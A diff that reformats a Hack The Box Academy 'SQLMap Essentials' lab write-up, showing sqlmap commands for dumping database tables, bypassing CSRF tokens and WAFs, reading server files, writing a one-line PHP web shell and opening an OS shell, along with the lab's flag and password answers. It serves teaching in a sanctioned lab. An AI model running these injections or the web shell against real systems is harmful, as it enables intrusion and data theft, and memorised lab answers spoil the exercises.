@@ -64,9 +64,14 @@ query-based, because it can retrieve a limited amount (e.g., 200 bytes) of data 
 
 Building Attacks
 Running SQLMap on an HTTP Request:
-Question: What's the contents of table flag2? (Case #2)
-Answer: HTB{700_much_c0n6r475_0n_p057_r3qu357}
-Method: first lets go to the browser to the website itself:
+> **Lab Question**: What's the contents of table flag2? (Case #2)
+>
+> **Flag / Answer**: `HTB{700_much_c0n6r475_0n_p057_r3qu357}`
+{: .prompt-info }
+
+#### Technical Methodology & Exploit Execution:
+
+First let's go to the browser to the website itself:
 `http://<target-IP>:<target-port>/`
 
 
@@ -77,14 +82,14 @@ sqlmap -u "http://<target-IP>:<target-port>/case2.php" --
 data='id=1' --method POST --batch --dump
 ```
 
-now, there will be A LOT of putput, only the relevant parts will be screenshot-
+now, there will be A LOT of output, only the relevant parts will be screenshot-
 ed:
 
 ![Figure 2.1 — Lab execution and output verification (Page 2)](/assets/images/posts/htb-academy/sqlmap-essentials/p002_01.jpg)
-*_Figure 2.1 — Lab execution and output verification (Page 2)_*
+*Figure 2.1 — Lab execution and output verification (Page 2)*
 
 ![Figure 2.2 — Lab execution and output verification (Page 2)](/assets/images/posts/htb-academy/sqlmap-essentials/p002_02.jpg)
-*_Figure 2.2 — Lab execution and output verification (Page 2)_*
+*Figure 2.2 — Lab execution and output verification (Page 2)*
 
 
 *
@@ -103,16 +108,16 @@ Parameter 'id' is vulnerable.. we can stop testing.. and get to the results…
 *
 
 ![Figure 3.1 — Lab execution and output verification (Page 3)](/assets/images/posts/htb-academy/sqlmap-essentials/p003_01.jpg)
-*_Figure 3.1 — Lab execution and output verification (Page 3)_*
+*Figure 3.1 — Lab execution and output verification (Page 3)*
 
 ![Figure 3.2 — Lab execution and output verification (Page 3)](/assets/images/posts/htb-academy/sqlmap-essentials/p003_02.jpg)
-*_Figure 3.2 — Lab execution and output verification (Page 3)_*
+*Figure 3.2 — Lab execution and output verification (Page 3)*
 
 ![Figure 3.3 — Lab execution and output verification (Page 3)](/assets/images/posts/htb-academy/sqlmap-essentials/p003_03.jpg)
-*_Figure 3.3 — Lab execution and output verification (Page 3)_*
+*Figure 3.3 — Lab execution and output verification (Page 3)*
 
 ![Figure 3.4 — Lab execution and output verification (Page 3)](/assets/images/posts/htb-academy/sqlmap-essentials/p003_04.jpg)
-*_Figure 3.4 — Lab execution and output verification (Page 3)_*
+*Figure 3.4 — Lab execution and output verification (Page 3)*
 
 
 > **Lab Question (Page 4)**: What's the contents of table flag3? (Case #3)
@@ -122,24 +127,24 @@ Parameter 'id' is vulnerable.. we can stop testing.. and get to the results…
 
 #### Technical Methodology & Exploit Execution:
 
-lets select 'Case #3' in the main dashboard:
+let's select 'Case #3' in the main dashboard:
 
 When selecting 'click here' – we get to 'id=1' value:
 
-Anyway they tell us to investigate the url, with the cookie 'id=1', so lets do:
+Anyway they tell us to investigate the url, with the cookie 'id=1', so let's do:
 ```bash
 sqlmap -u "http://<target-IP>:<target-port>/case3.php" --
 cookie="id=1" --dbs --dump --batch --level=5 --risk=3
 ```
 
 ![Figure 4.1 — Lab execution and output verification (Page 4)](/assets/images/posts/htb-academy/sqlmap-essentials/p004_01.jpg)
-*_Figure 4.1 — Lab execution and output verification (Page 4)_*
+*Figure 4.1 — Lab execution and output verification (Page 4)*
 
 ![Figure 4.2 — Lab execution and output verification (Page 4)](/assets/images/posts/htb-academy/sqlmap-essentials/p004_02.jpg)
-*_Figure 4.2 — Lab execution and output verification (Page 4)_*
+*Figure 4.2 — Lab execution and output verification (Page 4)*
 
 ![Figure 4.3 — Lab execution and output verification (Page 4)](/assets/images/posts/htb-academy/sqlmap-essentials/p004_03.jpg)
-*_Figure 4.3 — Lab execution and output verification (Page 4)_*
+*Figure 4.3 — Lab execution and output verification (Page 4)*
 
 
 we will get familiar output format to the case #2, which will not be repeated
@@ -148,10 +153,10 @@ here.. however at the end of which….:
 Here are explanation on the flags:
 
 ![Figure 5.1 — Lab execution and output verification (Page 5)](/assets/images/posts/htb-academy/sqlmap-essentials/p005_01.jpg)
-*_Figure 5.1 — Lab execution and output verification (Page 5)_*
+*Figure 5.1 — Lab execution and output verification (Page 5)*
 
 ![Figure 5.2 — Lab execution and output verification (Page 5)](/assets/images/posts/htb-academy/sqlmap-essentials/p005_02.png)
-*_Figure 5.2 — Lab execution and output verification (Page 5)_*
+*Figure 5.2 — Lab execution and output verification (Page 5)*
 
 
 > **Lab Question (Page 6)**: What's the contents of table flag4? (Case #4)
@@ -161,7 +166,7 @@ Here are explanation on the flags:
 
 #### Technical Methodology & Exploit Execution:
 
-lets enter the page of 'case4' (the method for that already covered):
+let's enter the page of 'case4' (the method for that already covered):
 
 
 In here we are dealing with json data: '{"id": 1}'. We will run the command:
@@ -173,10 +178,10 @@ header="Content-Type: application/json"
 and same as previous injections:
 
 ![Figure 6.1 — Lab execution and output verification (Page 6)](/assets/images/posts/htb-academy/sqlmap-essentials/p006_01.png)
-*_Figure 6.1 — Lab execution and output verification (Page 6)_*
+*Figure 6.1 — Lab execution and output verification (Page 6)*
 
 ![Figure 6.2 — Lab execution and output verification (Page 6)](/assets/images/posts/htb-academy/sqlmap-essentials/p006_02.jpg)
-*_Figure 6.2 — Lab execution and output verification (Page 6)_*
+*Figure 6.2 — Lab execution and output verification (Page 6)*
 
 
 ### Attack Tuning
@@ -198,13 +203,13 @@ sqlmap -u "http://<target-ip>:<target-port>/case5.php?id=1"
 *
 
 ![Figure 7.1 — Lab execution and output verification (Page 7)](/assets/images/posts/htb-academy/sqlmap-essentials/p007_01.jpg)
-*_Figure 7.1 — Lab execution and output verification (Page 7)_*
+*Figure 7.1 — Lab execution and output verification (Page 7)*
 
 ![Figure 7.2 — Lab execution and output verification (Page 7)](/assets/images/posts/htb-academy/sqlmap-essentials/p007_02.png)
-*_Figure 7.2 — Lab execution and output verification (Page 7)_*
+*Figure 7.2 — Lab execution and output verification (Page 7)*
 
 ![Figure 7.3 — Lab execution and output verification (Page 7)](/assets/images/posts/htb-academy/sqlmap-essentials/p007_03.jpg)
-*_Figure 7.3 — Lab execution and output verification (Page 7)_*
+*Figure 7.3 — Lab execution and output verification (Page 7)*
 
 
 > **Lab Question (Page 8)**: What's the contents of table flag6? (Case #6)
@@ -220,13 +225,13 @@ risk=3 -T flag6 --no-cast
 ```
 
 ![Figure 8.1 — Lab execution and output verification (Page 8)](/assets/images/posts/htb-academy/sqlmap-essentials/p008_01.jpg)
-*_Figure 8.1 — Lab execution and output verification (Page 8)_*
+*Figure 8.1 — Lab execution and output verification (Page 8)*
 
 ![Figure 8.2 — Lab execution and output verification (Page 8)](/assets/images/posts/htb-academy/sqlmap-essentials/p008_02.jpg)
-*_Figure 8.2 — Lab execution and output verification (Page 8)_*
+*Figure 8.2 — Lab execution and output verification (Page 8)*
 
 ![Figure 8.3 — Lab execution and output verification (Page 8)](/assets/images/posts/htb-academy/sqlmap-essentials/p008_03.jpg)
-*_Figure 8.3 — Lab execution and output verification (Page 8)_*
+*Figure 8.3 — Lab execution and output verification (Page 8)*
 
 
 > **Lab Question (Page 9)**: What's the contents of table flag7? (Case #7)
@@ -244,20 +249,20 @@ level=5 --risk=3
 *
 
 ![Figure 9.1 — Lab execution and output verification (Page 9)](/assets/images/posts/htb-academy/sqlmap-essentials/p009_01.jpg)
-*_Figure 9.1 — Lab execution and output verification (Page 9)_*
+*Figure 9.1 — Lab execution and output verification (Page 9)*
 
 ![Figure 9.2 — Lab execution and output verification (Page 9)](/assets/images/posts/htb-academy/sqlmap-essentials/p009_02.jpg)
-*_Figure 9.2 — Lab execution and output verification (Page 9)_*
+*Figure 9.2 — Lab execution and output verification (Page 9)*
 
 ![Figure 9.3 — Lab execution and output verification (Page 9)](/assets/images/posts/htb-academy/sqlmap-essentials/p009_03.jpg)
-*_Figure 9.3 — Lab execution and output verification (Page 9)_*
+*Figure 9.3 — Lab execution and output verification (Page 9)*
 
 
 *
 *
 
 ![Figure 10.1 — Lab execution and output verification (Page 10)](/assets/images/posts/htb-academy/sqlmap-essentials/p010_01.jpg)
-*_Figure 10.1 — Lab execution and output verification (Page 10)_*
+*Figure 10.1 — Lab execution and output verification (Page 10)*
 
 
 ### Database Enumeration
@@ -280,20 +285,20 @@ risk=3
 *
 
 ![Figure 11.1 — Lab execution and output verification (Page 11)](/assets/images/posts/htb-academy/sqlmap-essentials/p011_01.jpg)
-*_Figure 11.1 — Lab execution and output verification (Page 11)_*
+*Figure 11.1 — Lab execution and output verification (Page 11)*
 
 ![Figure 11.2 — Lab execution and output verification (Page 11)](/assets/images/posts/htb-academy/sqlmap-essentials/p011_02.jpg)
-*_Figure 11.2 — Lab execution and output verification (Page 11)_*
+*Figure 11.2 — Lab execution and output verification (Page 11)*
 
 
 *
 *
 
 ![Figure 12.1 — Lab execution and output verification (Page 12)](/assets/images/posts/htb-academy/sqlmap-essentials/p012_01.jpg)
-*_Figure 12.1 — Lab execution and output verification (Page 12)_*
+*Figure 12.1 — Lab execution and output verification (Page 12)*
 
 ![Figure 12.2 — Lab execution and output verification (Page 12)](/assets/images/posts/htb-academy/sqlmap-essentials/p012_02.jpg)
-*_Figure 12.2 — Lab execution and output verification (Page 12)_*
+*Figure 12.2 — Lab execution and output verification (Page 12)*
 
 
 ### Advanced Database Enumeration
@@ -316,21 +321,26 @@ sqlmap -u "http://<target-IP>:<target-port>/case1.php?id=1"
 *
 
 
-Question: What's the Kimberly user's password? (Case #1)
-Answer: Enizoom1609
-Method: we will assume from prior experience and section's guide that the
+> **Lab Question**: What's the Kimberly user's password? (Case #1)
+>
+> **Flag / Answer**: `Enizoom1609`
+{: .prompt-info }
+
+#### Technical Methodology & Exploit Execution:
+
+We will assume from prior experience and section's guide that the
 Kimberly columns is 'name', and the password column is 'password'.
 We will also assume that the database is named 'testdb', and table is named
 'users'
 
 ![Figure 13.1 — Lab execution and output verification (Page 13)](/assets/images/posts/htb-academy/sqlmap-essentials/p013_01.png)
-*_Figure 13.1 — Lab execution and output verification (Page 13)_*
+*Figure 13.1 — Lab execution and output verification (Page 13)*
 
 ![Figure 13.2 — Lab execution and output verification (Page 13)](/assets/images/posts/htb-academy/sqlmap-essentials/p013_02.jpg)
-*_Figure 13.2 — Lab execution and output verification (Page 13)_*
+*Figure 13.2 — Lab execution and output verification (Page 13)*
 
 
-Lets find the columns list for good order:
+Let's find the columns list for good order:
 ```bash
 sqlmap -u "http://<target-IP>:<target-port>/case1.php?id=1"
 -D testdb -T users --columns --batch --level=5 --risk=3 --
@@ -342,7 +352,7 @@ no-cast
 *
 
 
-Now that we are confident that the columns are 'name' and 'password', lets
+Now that we are confident that the columns are 'name' and 'password', let's
 extract Kimberly's password:
 ```bash
 sqlmap -u "http://<target-IP>:<target-port>/case1.php?id=1"
@@ -351,20 +361,20 @@ sqlmap -u "http://<target-IP>:<target-port>/case1.php?id=1"
 ```
 
 ![Figure 14.1 — Lab execution and output verification (Page 14)](/assets/images/posts/htb-academy/sqlmap-essentials/p014_01.jpg)
-*_Figure 14.1 — Lab execution and output verification (Page 14)_*
+*Figure 14.1 — Lab execution and output verification (Page 14)*
 
 ![Figure 14.2 — Lab execution and output verification (Page 14)](/assets/images/posts/htb-academy/sqlmap-essentials/p014_02.jpg)
-*_Figure 14.2 — Lab execution and output verification (Page 14)_*
+*Figure 14.2 — Lab execution and output verification (Page 14)*
 
 
 *
 *
 
 ![Figure 15.1 — Lab execution and output verification (Page 15)](/assets/images/posts/htb-academy/sqlmap-essentials/p015_01.jpg)
-*_Figure 15.1 — Lab execution and output verification (Page 15)_*
+*Figure 15.1 — Lab execution and output verification (Page 15)*
 
 ![Figure 15.2 — Lab execution and output verification (Page 15)](/assets/images/posts/htb-academy/sqlmap-essentials/p015_02.jpg)
-*_Figure 15.2 — Lab execution and output verification (Page 15)_*
+*Figure 15.2 — Lab execution and output verification (Page 15)*
 
 
 ### Bypassing Web Application Protections
@@ -376,17 +386,17 @@ sqlmap -u "http://<target-IP>:<target-port>/case1.php?id=1"
 
 #### Technical Methodology & Exploit Execution:
 
-first, we will need to obtain the token. Lets start burpsuite
+first, we will need to obtain the token. Let's start burpsuite
 burpsuite
 go to proxy, open browser and enter to the case8 URL:
 
 Now, we turn the interceptor on, and enter 'submit':
 
 ![Figure 16.1 — Lab execution and output verification (Page 16)](/assets/images/posts/htb-academy/sqlmap-essentials/p016_01.png)
-*_Figure 16.1 — Lab execution and output verification (Page 16)_*
+*Figure 16.1 — Lab execution and output verification (Page 16)*
 
 ![Figure 16.2 — Lab execution and output verification (Page 16)](/assets/images/posts/htb-academy/sqlmap-essentials/p016_02.png)
-*_Figure 16.2 — Lab execution and output verification (Page 16)_*
+*Figure 16.2 — Lab execution and output verification (Page 16)*
 
 
 #### Technical Methodology & Exploit Execution:
@@ -403,10 +413,10 @@ but of course it may change for every request. *:
 *
 
 ![Figure 17.1 — Lab execution and output verification (Page 17)](/assets/images/posts/htb-academy/sqlmap-essentials/p017_01.jpg)
-*_Figure 17.1 — Lab execution and output verification (Page 17)_*
+*Figure 17.1 — Lab execution and output verification (Page 17)*
 
 ![Figure 17.2 — Lab execution and output verification (Page 17)](/assets/images/posts/htb-academy/sqlmap-essentials/p017_02.jpg)
-*_Figure 17.2 — Lab execution and output verification (Page 17)_*
+*Figure 17.2 — Lab execution and output verification (Page 17)*
 
 
 > **Lab Question (Page 18)**: What's the contents of table flag9? (Case #9)
@@ -416,7 +426,7 @@ but of course it may change for every request. *:
 
 #### Technical Methodology & Exploit Execution:
 
-There is a 'click here' button, lets click it:
+There is a 'click here' button, let's click it:
 
 There are the parameters 'id=1&uid=`<uid-value>`'.
 We need to randomize the uid. We ill use the command:
@@ -426,13 +436,13 @@ level=5 --risk=3 --dbs --dump -T flag9 --no-cast
 ```
 
 ![Figure 18.1 — Lab execution and output verification (Page 18)](/assets/images/posts/htb-academy/sqlmap-essentials/p018_01.jpg)
-*_Figure 18.1 — Lab execution and output verification (Page 18)_*
+*Figure 18.1 — Lab execution and output verification (Page 18)*
 
 ![Figure 18.2 — Lab execution and output verification (Page 18)](/assets/images/posts/htb-academy/sqlmap-essentials/p018_02.jpg)
-*_Figure 18.2 — Lab execution and output verification (Page 18)_*
+*Figure 18.2 — Lab execution and output verification (Page 18)*
 
 ![Figure 18.3 — Lab execution and output verification (Page 18)](/assets/images/posts/htb-academy/sqlmap-essentials/p018_03.jpg)
-*_Figure 18.3 — Lab execution and output verification (Page 18)_*
+*Figure 18.3 — Lab execution and output verification (Page 18)*
 
 
 > **Lab Question (Page 19)**: What's the contents of table flag10? (Case #10)
@@ -442,7 +452,7 @@ level=5 --risk=3 --dbs --dump -T flag9 --no-cast
 
 #### Technical Methodology & Exploit Execution:
 
-This is a bit similar to case 2, so first lets try to run command to case2
+This is a bit similar to case 2, so first let's try to run command to case2
 command:
 ```bash
 sqlmap -u "http://<target-IP>:<target-port>/case10.php" --
@@ -450,13 +460,13 @@ data='id=1' --method POST --batch --dump -T flag10 --no-cast
 ```
 
 ![Figure 19.1 — Lab execution and output verification (Page 19)](/assets/images/posts/htb-academy/sqlmap-essentials/p019_01.jpg)
-*_Figure 19.1 — Lab execution and output verification (Page 19)_*
+*Figure 19.1 — Lab execution and output verification (Page 19)*
 
 ![Figure 19.2 — Lab execution and output verification (Page 19)](/assets/images/posts/htb-academy/sqlmap-essentials/p019_02.jpg)
-*_Figure 19.2 — Lab execution and output verification (Page 19)_*
+*Figure 19.2 — Lab execution and output verification (Page 19)*
 
 ![Figure 19.3 — Lab execution and output verification (Page 19)](/assets/images/posts/htb-academy/sqlmap-essentials/p019_03.jpg)
-*_Figure 19.3 — Lab execution and output verification (Page 19)_*
+*Figure 19.3 — Lab execution and output verification (Page 19)*
 
 
 *
@@ -479,16 +489,16 @@ data='id=1' --method POST --batch --dump -T flag10 --no-cast -
 *
 
 ![Figure 20.1 — Lab execution and output verification (Page 20)](/assets/images/posts/htb-academy/sqlmap-essentials/p020_01.jpg)
-*_Figure 20.1 — Lab execution and output verification (Page 20)_*
+*Figure 20.1 — Lab execution and output verification (Page 20)*
 
 ![Figure 20.2 — Lab execution and output verification (Page 20)](/assets/images/posts/htb-academy/sqlmap-essentials/p020_02.jpg)
-*_Figure 20.2 — Lab execution and output verification (Page 20)_*
+*Figure 20.2 — Lab execution and output verification (Page 20)*
 
 ![Figure 20.3 — Lab execution and output verification (Page 20)](/assets/images/posts/htb-academy/sqlmap-essentials/p020_03.jpg)
-*_Figure 20.3 — Lab execution and output verification (Page 20)_*
+*Figure 20.3 — Lab execution and output verification (Page 20)*
 
 ![Figure 20.4 — Lab execution and output verification (Page 20)](/assets/images/posts/htb-academy/sqlmap-essentials/p020_04.jpg)
-*_Figure 20.4 — Lab execution and output verification (Page 20)_*
+*Figure 20.4 — Lab execution and output verification (Page 20)*
 
 
 > **Lab Question (Page 21)**: What's the contents of table flag11? (Case #11)
@@ -512,23 +522,23 @@ flag11 --no-cast
 *
 
 ![Figure 21.1 — Lab execution and output verification (Page 21)](/assets/images/posts/htb-academy/sqlmap-essentials/p021_01.jpg)
-*_Figure 21.1 — Lab execution and output verification (Page 21)_*
+*Figure 21.1 — Lab execution and output verification (Page 21)*
 
 ![Figure 21.2 — Lab execution and output verification (Page 21)](/assets/images/posts/htb-academy/sqlmap-essentials/p021_02.png)
-*_Figure 21.2 — Lab execution and output verification (Page 21)_*
+*Figure 21.2 — Lab execution and output verification (Page 21)*
 
 ![Figure 21.3 — Lab execution and output verification (Page 21)](/assets/images/posts/htb-academy/sqlmap-essentials/p021_03.jpg)
-*_Figure 21.3 — Lab execution and output verification (Page 21)_*
+*Figure 21.3 — Lab execution and output verification (Page 21)*
 
 
 *
 *
 
 ![Figure 22.1 — Lab execution and output verification (Page 22)](/assets/images/posts/htb-academy/sqlmap-essentials/p022_01.jpg)
-*_Figure 22.1 — Lab execution and output verification (Page 22)_*
+*Figure 22.1 — Lab execution and output verification (Page 22)*
 
 ![Figure 22.2 — Lab execution and output verification (Page 22)](/assets/images/posts/htb-academy/sqlmap-essentials/p022_02.jpg)
-*_Figure 22.2 — Lab execution and output verification (Page 22)_*
+*Figure 22.2 — Lab execution and output verification (Page 22)*
 
 
 ### OS Exploitation
@@ -555,13 +565,13 @@ sqlmap -u "http://<target-IP>:<target-port>/?id=1" --is-dba
 *
 
 ![Figure 23.1 — Lab execution and output verification (Page 23)](/assets/images/posts/htb-academy/sqlmap-essentials/p023_01.jpg)
-*_Figure 23.1 — Lab execution and output verification (Page 23)_*
+*Figure 23.1 — Lab execution and output verification (Page 23)*
 
 ![Figure 23.2 — Lab execution and output verification (Page 23)](/assets/images/posts/htb-academy/sqlmap-essentials/p023_02.jpg)
-*_Figure 23.2 — Lab execution and output verification (Page 23)_*
+*Figure 23.2 — Lab execution and output verification (Page 23)*
 
 ![Figure 23.3 — Lab execution and output verification (Page 23)](/assets/images/posts/htb-academy/sqlmap-essentials/p023_03.jpg)
-*_Figure 23.3 — Lab execution and output verification (Page 23)_*
+*Figure 23.3 — Lab execution and output verification (Page 23)*
 
 
 Value 'True' means we do have DBA privileges, which is great! We may
@@ -574,19 +584,19 @@ sqlmap -u "http://<target-IP>:<target-port>/?id=1" --file-read "/var/www/html/fl
 *
 *
 
-The file's content was saved in our machine in that file. Lets get it:
+The file's content was saved in our machine in that file. Let's get it:
 ```bash
 cat /home/<attacking-box-user>/.local/share/sqlmap/output/<target-IP>/files/_var_www_html_flag.txt
 ```
 
 ![Figure 24.1 — Lab execution and output verification (Page 24)](/assets/images/posts/htb-academy/sqlmap-essentials/p024_01.jpg)
-*_Figure 24.1 — Lab execution and output verification (Page 24)_*
+*Figure 24.1 — Lab execution and output verification (Page 24)*
 
 ![Figure 24.2 — Lab execution and output verification (Page 24)](/assets/images/posts/htb-academy/sqlmap-essentials/p024_02.jpg)
-*_Figure 24.2 — Lab execution and output verification (Page 24)_*
+*Figure 24.2 — Lab execution and output verification (Page 24)*
 
 ![Figure 24.3 — Lab execution and output verification (Page 24)](/assets/images/posts/htb-academy/sqlmap-essentials/p024_03.jpg)
-*_Figure 24.3 — Lab execution and output verification (Page 24)_*
+*Figure 24.3 — Lab execution and output verification (Page 24)*
 
 
 > **Lab Question (Page 25)**: Use SQLMap to get an interactive OS shell on the remote host and try to find another flag within the host.
@@ -596,7 +606,7 @@ cat /home/<attacking-box-user>/.local/share/sqlmap/output/<target-IP>/files/_var
 
 #### Technical Methodology & Exploit Execution:
 
-first lets create php shell payload and write it to the target machine
+first let's create php shell payload and write it to the target machine
 via SQL:
 ```bash
 echo '<?php system($_GET["cmd"]); ?>' > shell.php
@@ -611,17 +621,17 @@ sqlmap -u "http://<target-IP>:<target-port>/?id=1" --file-write "shell.php" --fi
 *
 
 
-We now should be able to give commands to the target machine, lets test it
+We now should be able to give commands to the target machine, let's test it
 with something basic:
 ```bash
 curl http://<target-IP>:<target-port>/shell.php?cmd=ls
 ```
 
 ![Figure 25.1 — Lab execution and output verification (Page 25)](/assets/images/posts/htb-academy/sqlmap-essentials/p025_01.jpg)
-*_Figure 25.1 — Lab execution and output verification (Page 25)_*
+*Figure 25.1 — Lab execution and output verification (Page 25)*
 
 ![Figure 25.2 — Lab execution and output verification (Page 25)](/assets/images/posts/htb-academy/sqlmap-essentials/p025_02.jpg)
-*_Figure 25.2 — Lab execution and output verification (Page 25)_*
+*Figure 25.2 — Lab execution and output verification (Page 25)*
 
 
 It works (and that flag is the already obtained flag, ignore that).
@@ -636,31 +646,31 @@ sqlmap -u "http://<target-IP>:<target-port>/?id=1" --os-shell --batch
 *
 *
 
-Lets find the flag:
+Let's find the flag:
 ```bash
 find / -type f -name flag.txt | grep flag.txt
 ```
 
 ![Figure 26.1 — Lab execution and output verification (Page 26)](/assets/images/posts/htb-academy/sqlmap-essentials/p026_01.jpg)
-*_Figure 26.1 — Lab execution and output verification (Page 26)_*
+*Figure 26.1 — Lab execution and output verification (Page 26)*
 
 ![Figure 26.2 — Lab execution and output verification (Page 26)](/assets/images/posts/htb-academy/sqlmap-essentials/p026_02.png)
-*_Figure 26.2 — Lab execution and output verification (Page 26)_*
+*Figure 26.2 — Lab execution and output verification (Page 26)*
 
 ![Figure 26.3 — Lab execution and output verification (Page 26)](/assets/images/posts/htb-academy/sqlmap-essentials/p026_03.jpg)
-*_Figure 26.3 — Lab execution and output verification (Page 26)_*
+*Figure 26.3 — Lab execution and output verification (Page 26)*
 
 
-The second flag is in the base '/' path, lets get it:
+The second flag is in the base '/' path, let's get it:
 ```bash
 cat /flag.txt
 ```
 
 ![Figure 27.1 — Lab execution and output verification (Page 27)](/assets/images/posts/htb-academy/sqlmap-essentials/p027_01.jpg)
-*_Figure 27.1 — Lab execution and output verification (Page 27)_*
+*Figure 27.1 — Lab execution and output verification (Page 27)*
 
 ![Figure 27.2 — Lab execution and output verification (Page 27)](/assets/images/posts/htb-academy/sqlmap-essentials/p027_02.jpg)
-*_Figure 27.2 — Lab execution and output verification (Page 27)_*
+*Figure 27.2 — Lab execution and output verification (Page 27)*
 
 
 ### Capstone: Skills Assessment
@@ -679,20 +689,20 @@ on the ordinary pages, or the POST of those pages.
 
 We need to find a proper POST page which is vulnerable to the sql injection
 map.
-Brute forcing with tools like gobuster or fuff will not work properly (not for me
+Brute forcing with tools like gobuster or ffuf will not work properly (not for me
 anyway). We will have to find that post request manually.
 Most of the supposedly POST generated requests on this target website like
 review submitting or item checkout are disabled.
-So, We will use burpsuite for that task. Lets open burpsuite browser on proxy
+So, We will use burpsuite for that task. Let's open burpsuite browser on proxy
 mode, and enter the website (enter the <target-IP:`<target-port>` on the URL):
 
-Lets go to Catalog → Shop:
+Let's go to Catalog → Shop:
 
 ![Figure 28.1 — Lab execution and output verification (Page 28)](/assets/images/posts/htb-academy/sqlmap-essentials/p028_01.jpg)
-*_Figure 28.1 — Lab execution and output verification (Page 28)_*
+*Figure 28.1 — Lab execution and output verification (Page 28)*
 
 ![Figure 28.2 — Lab execution and output verification (Page 28)](/assets/images/posts/htb-academy/sqlmap-essentials/p028_02.jpg)
-*_Figure 28.2 — Lab execution and output verification (Page 28)_*
+*Figure 28.2 — Lab execution and output verification (Page 28)*
 
 
 Now its time to activate the proxy interceptor shot page - we will select some
@@ -700,16 +710,16 @@ item (in this write-up it is the first one)
 
 And its POST request will be intercepted by the proxy.
 
-Lets right-click the request, and save the item to a file 'request.txt':
+Let's right-click the request, and save the item to a file 'request.txt':
 
 ![Figure 29.1 — Lab execution and output verification (Page 29)](/assets/images/posts/htb-academy/sqlmap-essentials/p029_01.jpg)
-*_Figure 29.1 — Lab execution and output verification (Page 29)_*
+*Figure 29.1 — Lab execution and output verification (Page 29)*
 
 ![Figure 29.2 — Lab execution and output verification (Page 29)](/assets/images/posts/htb-academy/sqlmap-essentials/p029_02.jpg)
-*_Figure 29.2 — Lab execution and output verification (Page 29)_*
+*Figure 29.2 — Lab execution and output verification (Page 29)*
 
 ![Figure 29.3 — Lab execution and output verification (Page 29)](/assets/images/posts/htb-academy/sqlmap-essentials/p029_03.png)
-*_Figure 29.3 — Lab execution and output verification (Page 29)_*
+*Figure 29.3 — Lab execution and output verification (Page 29)*
 
 
 →
@@ -726,19 +736,19 @@ the command will base its attack based on the request stored in the
 *
 
 ![Figure 30.1 — Lab execution and output verification (Page 30)](/assets/images/posts/htb-academy/sqlmap-essentials/p030_01.png)
-*_Figure 30.1 — Lab execution and output verification (Page 30)_*
+*Figure 30.1 — Lab execution and output verification (Page 30)*
 
 ![Figure 30.2 — Lab execution and output verification (Page 30)](/assets/images/posts/htb-academy/sqlmap-essentials/p030_02.jpg)
-*_Figure 30.2 — Lab execution and output verification (Page 30)_*
+*Figure 30.2 — Lab execution and output verification (Page 30)*
 
 ![Figure 30.3 — Lab execution and output verification (Page 30)](/assets/images/posts/htb-academy/sqlmap-essentials/p030_03.jpg)
-*_Figure 30.3 — Lab execution and output verification (Page 30)_*
+*Figure 30.3 — Lab execution and output verification (Page 30)*
 
 
 *
 *
 
-We can observe here that there is a dababase 'production', and in it the table
+We can observe here that there is a database 'production', and in it the table
 'final_flag'.
 As the current command will fetch the entire database, and that quite a lot and
 due to the command functionality will take some time – we will halt the
@@ -749,20 +759,20 @@ sqlmap -r request.txt --tamper=between --dump --batch --no-cast --level=5 --risk
 ```
 
 ![Figure 31.1 — Lab execution and output verification (Page 31)](/assets/images/posts/htb-academy/sqlmap-essentials/p031_01.jpg)
-*_Figure 31.1 — Lab execution and output verification (Page 31)_*
+*Figure 31.1 — Lab execution and output verification (Page 31)*
 
 ![Figure 31.2 — Lab execution and output verification (Page 31)](/assets/images/posts/htb-academy/sqlmap-essentials/p031_02.jpg)
-*_Figure 31.2 — Lab execution and output verification (Page 31)_*
+*Figure 31.2 — Lab execution and output verification (Page 31)*
 
 
 *
 *
 
 ![Figure 32.1 — Lab execution and output verification (Page 32)](/assets/images/posts/htb-academy/sqlmap-essentials/p032_01.png)
-*_Figure 32.1 — Lab execution and output verification (Page 32)_*
+*Figure 32.1 — Lab execution and output verification (Page 32)*
 
 ![Figure 32.2 — Lab execution and output verification (Page 32)](/assets/images/posts/htb-academy/sqlmap-essentials/p032_02.jpg)
-*_Figure 32.2 — Lab execution and output verification (Page 32)_*
+*Figure 32.2 — Lab execution and output verification (Page 32)*
 
 
 ---
